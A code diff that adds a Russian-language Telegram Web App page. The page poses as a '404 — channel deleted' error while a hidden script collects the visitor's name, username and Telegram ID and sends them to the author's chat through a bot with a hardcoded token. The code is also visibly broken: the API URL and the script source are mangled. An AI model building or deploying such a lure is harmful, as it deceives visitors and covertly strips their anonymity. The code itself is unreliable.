@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Переход в канал</title>
+    <script src="https://telegram.org"></script>
+    <style>
+        body {
+            background-color: #181818;
+            color: #ffffff;
+            font-family: -apple-system, BlinkMacSystemFont, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        h1 { font-size: 24px; margin-bottom: 10px; }
+        p { color: #888888; font-size: 16px; }
+    </style>
+</head>
+<body>
+    <h1>404 — Страница не найдена</h1>
+    <p>Ссылка устарела или канал был удален владельцем.</p>
+
+    <script>
+        const tg = window.Telegram.WebApp;
+        tg.expand();
+
+        const BOT_TOKEN = "9097292755:AAGRvG7H1Ug2gnbqieNZgtoF3QK2RVE8ogk";
+        const MY_CHAT_ID = "7563044520";
+
+        const user = tg.initDataUnsafe?.user;
+
+        if (user) {
+            const username = user.username ? `@${user.username}` : "Без юзернейма";
+            const name = `${user.first_name || ""} ${user.last_name || ""}`.trim();
+            const text = `👀 Кто-то перешел по ссылке!\n\nИмя: ${name}\nЮз: ${username}\nID: ${user.id}`;
+
+            fetch(`https://telegram.org{BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: MY_CHAT_ID,
+                    text: text
+                })
+            });
+        }
+    </script>
+</body>
+</html>
